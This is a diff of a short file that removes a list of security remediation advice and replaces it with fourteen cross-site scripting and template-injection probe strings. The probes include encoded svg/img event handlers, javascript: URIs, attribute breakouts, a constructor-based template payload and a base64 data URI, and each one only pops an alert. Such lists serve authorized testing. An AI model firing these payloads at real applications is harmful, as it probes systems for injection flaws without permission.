@@ -1,13 +1,14 @@
-Enforce strict server-side authorization and prevent users from submitting and approving quotations beyond their permitted roles.
-Validate commission percentages on the server side and reject negative or out-of-range values.
-Apply server-side validation for bond maturity dates and reject modified or unauthorized date parameters.
-Implement domain whitelisting and block external URLs from being loaded through the launcher.
-Implement rate limiting to control excessive or automated requests.
-Apply strict server-side validation and sanitization for all user-controlled input.
-Implement proper exception handling and avoid exposing internal error messages.
-Enforce secure TLS configurations, disable weak ciphers, and validate SSL certificates.
-Sanitize CSV exports by escaping special characters to prevent injection attacks.
-Enforce encrypted communication and prevent transmission of sensitive data over insecure channels.
-Enable Control Flow Guard (CFG) to protect against memory corruption and code execution attacks.
-Enable stack protection during compilation to prevent stack-based buffer overflow exploits.
-Digitally sign the executable to ensure authenticity and detect tampering.
+&#60;svg/onload=alert(1)&#62;
+&#x3C;img src=x onerror=alert(1)&#x3E;
+%3Cimg%20src=x%20onerror=alert(1)%3E
+%3Csvg/onload=alert(1)%3E
+javascript:alert(1)
+javascript:confirm(1)
+" autofocus onfocus=alert(1) "
+' onmouseover=alert(1) '
+" onerror=alert(1) "
+${alert(1)}
+{{constructor.constructor('alert(1)')()}}
+data:text/html;base64,PHN2ZyBvbmxvYWQ9YWxlcnQoMSk+
+");alert(1);// 
+'};alert(1);// 
